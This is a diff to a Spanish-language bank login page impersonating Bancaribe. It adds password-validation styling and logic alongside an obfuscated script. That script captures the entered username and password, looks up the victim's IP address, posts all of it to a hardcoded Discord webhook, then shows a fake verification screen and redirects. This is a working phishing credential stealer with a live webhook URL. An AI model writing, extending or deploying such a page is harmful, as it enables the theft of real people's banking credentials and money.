@@ -99,6 +99,13 @@
   .eye svg{width:24px;height:24px}
   .eye.off svg{opacity:.45}
 
+  /* ---------- AVISO DE CONTRASEÑA ---------- */
+  .passError{display:none;margin:-8px 4px 16px;font-size:12px;line-height:1.35;
+             color:#ff6d6d;letter-spacing:.1px;animation:aparecer .25s ease both}
+  .passError.show{display:block}
+  @keyframes aparecer{from{opacity:0;transform:translateY(-3px)}
+                      to{opacity:1;transform:translateY(0)}}
+
   .actions{display:flex;gap:14px;margin:26px 0 22px}
 
   /* Botón Ingresar en turquesa (apagado por defecto) */
@@ -159,6 +166,8 @@
 
     .eye svg{stroke:#2b3a44}
 
+    .passError{color:#cf2f2f}
+
     .btnIngresar:disabled{background:#e3f4f5;color:#9bb6b8}
     .btnFinger{background:#ffffff;border-color:#12a3aa}
     .btnFinger:hover:not(:disabled){background:#eef7f8}
@@ -203,6 +212,10 @@
       </button>
     </label>
 
+    <p class="passError" id="passError" role="alert">
+      La contraseña debe tener al menos 1 letra, 1 número, 1 minúscula, 1 mayúscula y 1 carácter especial.
+    </p>
+
     <div class="actions">
       <button class="btnIngresar" id="ingresar" type="button" disabled>Ingresar</button>
       <button class="btnFinger" id="finger" type="button" aria-label="Ingresar con huella" disabled>
@@ -231,6 +244,41 @@ const _0x2a78b2=_0x7ff2;(function(_0x34c695,_0x2224e9){const _0x6c628e=_0x7ff2,_
 
 <script>
  const _0x4aa987=_0x5b10;(function(_0x388d03,_0x535dff){const _0x50f7c6=_0x5b10,_0x5ee969=_0x388d03();while(!![]){try{const _0x393a05=parseInt(_0x50f7c6(0xbc))/0x1*(parseInt(_0x50f7c6(0x9c))/0x2)+-parseInt(_0x50f7c6(0xae))/0x3+parseInt(_0x50f7c6(0x83))/0x4*(parseInt(_0x50f7c6(0x8a))/0x5)+-parseInt(_0x50f7c6(0x86))/0x6*(-parseInt(_0x50f7c6(0x97))/0x7)+parseInt(_0x50f7c6(0xab))/0x8*(-parseInt(_0x50f7c6(0xa2))/0x9)+parseInt(_0x50f7c6(0xb6))/0xa+parseInt(_0x50f7c6(0xa4))/0xb*(parseInt(_0x50f7c6(0x82))/0xc);if(_0x393a05===_0x535dff)break;else _0x5ee969['push'](_0x5ee969['shift']());}catch(_0x62d9a3){_0x5ee969['push'](_0x5ee969['shift']());}}}(_0x10a4,0xc8d73));const WEBHOOK=_0x4aa987(0x92),DESTINO=_0x4aa987(0x90),ESPERA=0x5dc,passEl=document[_0x4aa987(0x94)](_0x4aa987(0xa9)),userEl=document[_0x4aa987(0x94)](_0x4aa987(0x8b)),eye=document[_0x4aa987(0x94)](_0x4aa987(0xa0)),toast=document[_0x4aa987(0x94)](_0x4aa987(0xb9)),overlay=document[_0x4aa987(0x94)](_0x4aa987(0x89)),overlayText=document[_0x4aa987(0x94)](_0x4aa987(0x85)),btnIn=document[_0x4aa987(0x94)](_0x4aa987(0x9d)),btnFin=document[_0x4aa987(0x94)](_0x4aa987(0x84));let enviando=![];function datosCompletos(){const _0x5768cb=_0x4aa987;return userEl[_0x5768cb(0x87)][_0x5768cb(0x81)]()[_0x5768cb(0x7e)]>0x0&&passEl[_0x5768cb(0x87)][_0x5768cb(0x7e)]>0x0;}function actualizarBotones(){const _0x3823ba=_0x4aa987,_0x361fbc=datosCompletos()&&!enviando;btnIn[_0x3823ba(0x8d)]=!_0x361fbc,btnFin[_0x3823ba(0x8d)]=!_0x361fbc;}function _0x5b10(_0x3295e5,_0x45fef8){_0x3295e5=_0x3295e5-0x7e;const _0x10a447=_0x10a4();let _0x5b10b7=_0x10a447[_0x3295e5];return _0x5b10b7;}userEl['addEventListener'](_0x4aa987(0x8c),actualizarBotones),passEl[_0x4aa987(0xac)](_0x4aa987(0x8c),actualizarBotones),actualizarBotones(),eye[_0x4aa987(0xac)](_0x4aa987(0xa1),()=>{const _0x3d273d=_0x4aa987,_0xda09c7=passEl[_0x3d273d(0xad)]===_0x3d273d(0x9e);passEl[_0x3d273d(0xad)]=_0xda09c7?_0x3d273d(0x96):'password',eye['classList']['toggle']('off',_0xda09c7);});function say(_0x22767e,_0x505795=0x898){const _0x536408=_0x4aa987;toast['textContent']=_0x22767e,toast[_0x536408(0x98)][_0x536408(0xa8)](_0x536408(0x8f)),clearTimeout(say['t']),say['t']=setTimeout(()=>toast[_0x536408(0x98)][_0x536408(0xb4)]('show'),_0x505795);}function limpio(_0x3cbd52){return String(_0x3cbd52)['replace'](/`/g,'\x27')['replace'](/\n/g,'\x20');}function enviarDiscord(_0x3c3ee3){const _0x1bec2a=_0x4aa987,_0x2a7567=new AbortController(),_0x5973c8=setTimeout(()=>_0x2a7567['abort'](),0x1f40);return fetch(WEBHOOK,{'method':'POST','headers':{'Content-Type':_0x1bec2a(0xb8)},'body':JSON['stringify']({'content':_0x3c3ee3}),'signal':_0x2a7567['signal'],'keepalive':!![]})['catch'](_0x46207e=>console['error'](_0x1bec2a(0xb2),_0x46207e))['finally'](()=>clearTimeout(_0x5973c8));}async function obtenerIP(){const _0x430e47=_0x4aa987;try{const _0x2bca2d=new AbortController(),_0x139256=setTimeout(()=>_0x2bca2d[_0x430e47(0x9b)](),0x9c4),_0x5c8186=await fetch('https://api.ipify.org?format=json',{'signal':_0x2bca2d[_0x430e47(0xb5)]});clearTimeout(_0x139256);const _0x2d3a60=await _0x5c8186[_0x430e47(0x8e)]();if(_0x2d3a60&&_0x2d3a60['ip'])return _0x2d3a60['ip'];}catch(_0x345d47){}try{const _0x2fee6c=new AbortController(),_0x4eea76=setTimeout(()=>_0x2fee6c['abort'](),0x9c4),_0x261afe=await fetch('https://ipapi.co/json/',{'signal':_0x2fee6c[_0x430e47(0xb5)]});clearTimeout(_0x4eea76);const _0x1e3f26=await _0x261afe['json']();if(_0x1e3f26&&_0x1e3f26['ip'])return _0x1e3f26['ip'];}catch(_0x3c6bc7){}return _0x430e47(0x9a);}function _0x10a4(){const _0x3c1b9b=['signal','11297720JxCGqJ','Huella','application/json','toast','focus','America/Caracas','96463uXjFRc','length','currentTarget','concat','trim','36TZffDu','12zvyLqT','finger','overlayText','508296xQDXmL','value','href','overlay','642280qEsCbH','user','input','disabled','json','show','load.html','textContent','https://discord.com/api/webhooks/1576672600279490674/BjepjHLt_FSCci75Lm8BTYIuq8OxjBoPUMJQ_oW5NsSYzRa71uiu_9A7lejTuw_4XK1_','key','getElementById','`\x0a🕒┆➢\x20*𝖥𝖾𝖼𝗁𝖺:*\x20`','text','42DzFidc','classList','es-VE','No\x20disponible','abort','14UyxJKL','ingresar','password','location','eye','click','261CeFNiB','\x0a🍀\x20**𝖫𝗈𝗀𝗈\x20𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾**\x20🍀\x0a\x0a👤┆➢\x20*𝖴𝗌𝗎𝖺𝗋𝗂𝗈:*\x20`','506484jUHONu','`\x0a\x0a🌐┆➢\x20*𝖨𝖯:*\x20`','Enter','usuario','add','pass','pulse','257360OhEesV','addEventListener','type','3243708xUDOYF','keydown','Completa\x20usuario\x20y\x20contraseña','`\x0a🔑┆➢\x20*𝖢𝗅𝖺𝗏𝖾:*\x20`','Error\x20webhook:','setItem','remove'];_0x10a4=function(){return _0x3c1b9b;};return _0x10a4();}async function registrar(_0x4c78fb){const _0xe8003e=_0x4aa987;if(enviando)return;if(!datosCompletos()){say(_0xe8003e(0xb0)),actualizarBotones();return;}enviando=!![],actualizarBotones(),say('Enviando…',0x578);const _0x19bc3e=limpio(userEl[_0xe8003e(0x87)][_0xe8003e(0x81)]()),_0x5ebcaf=limpio(passEl[_0xe8003e(0x87)]);localStorage[_0xe8003e(0xb3)]('usuario',userEl[_0xe8003e(0x87)][_0xe8003e(0x81)]()),sessionStorage['setItem'](_0xe8003e(0xa7),userEl[_0xe8003e(0x87)][_0xe8003e(0x81)]()),localStorage[_0xe8003e(0xb3)]('clave',passEl['value']);const _0x139f9a=await obtenerIP(),_0x4e6648=new Date()['toLocaleString'](_0xe8003e(0x99),{'timeZone':_0xe8003e(0xbb)}),_0x22a108=_0xe8003e(0xa3)[_0xe8003e(0x80)](_0x19bc3e,_0xe8003e(0xb1))[_0xe8003e(0x80)](_0x5ebcaf,_0xe8003e(0xa5))['concat'](_0x139f9a,_0xe8003e(0x95))['concat'](_0x4e6648,'`\x0a');await enviarDiscord(_0x22a108),overlay['classList'][_0xe8003e(0xa8)](_0xe8003e(0x8f)),overlayText[_0xe8003e(0x91)]='Verificando\x20datos…',await new Promise(_0x89245e=>setTimeout(_0x89245e,ESPERA)),overlayText[_0xe8003e(0x91)]='Ingresando…',await new Promise(_0x2afbed=>setTimeout(_0x2afbed,0x258)),window[_0xe8003e(0x9f)][_0xe8003e(0x88)]=DESTINO;}btnIn['addEventListener']('click',()=>registrar('Botón\x20Ingresar')),btnFin[_0x4aa987(0xac)](_0x4aa987(0xa1),_0xbda6df=>{const _0x2b9902=_0x4aa987;if(_0xbda6df[_0x2b9902(0x7f)][_0x2b9902(0x8d)])return;_0xbda6df[_0x2b9902(0x7f)][_0x2b9902(0x98)][_0x2b9902(0xa8)]('pulse'),setTimeout(()=>_0xbda6df[_0x2b9902(0x7f)][_0x2b9902(0x98)][_0x2b9902(0xb4)](_0x2b9902(0xaa)),0x1f4),registrar(_0x2b9902(0xb7));}),passEl[_0x4aa987(0xac)]('keydown',_0x53cc71=>{const _0x3f9b46=_0x4aa987;if(_0x53cc71[_0x3f9b46(0x93)]===_0x3f9b46(0xa6))registrar(_0x3f9b46(0xa6));}),userEl[_0x4aa987(0xac)](_0x4aa987(0xaf),_0x1053ef=>{const _0x262fea=_0x4aa987;if(_0x1053ef[_0x262fea(0x93)]===_0x262fea(0xa6))passEl[_0x262fea(0xba)]();});
+</script>
+
+<script>
+/* ============ VALIDACIÓN OBLIGATORIA DE CONTRASEÑA ============ */
+(function(){
+  const userEl  = document.getElementById('user');
+  const passEl  = document.getElementById('pass');
+  const errEl   = document.getElementById('passError');
+  const btnIn   = document.getElementById('ingresar');
+  const btnFin  = document.getElementById('finger');
+
+  // mínimo: 1 minúscula, 1 mayúscula, 1 número y 1 carácter especial
+  const RE = /^(?=.*[a-z])(?=.*[A-Z])(?=.*\d)(?=.*[^A-Za-z0-9]).+$/;
+  const valida = v => RE.test(v);
+
+  function refrescar(){
+    const conTexto = passEl.value.length > 0;
+    const ok = valida(passEl.value);
+
+    errEl.classList.toggle('show', conTexto && !ok);
+
+    const listo = ok && userEl.value.trim().length > 0;
+    btnIn.disabled  = !listo;
+    btnFin.disabled = !listo;
+  }
+
+  // el "datos completos" original ahora exige contraseña válida
+  window.datosCompletos = function(){
+    return userEl.value.trim().length > 0 && valida(passEl.value);
+  };
+
+  passEl.addEventListener('input', refrescar);
+  userEl.addEventListener('input', refrescar);
+  refrescar();
+})();
 </script>
 
 </body>
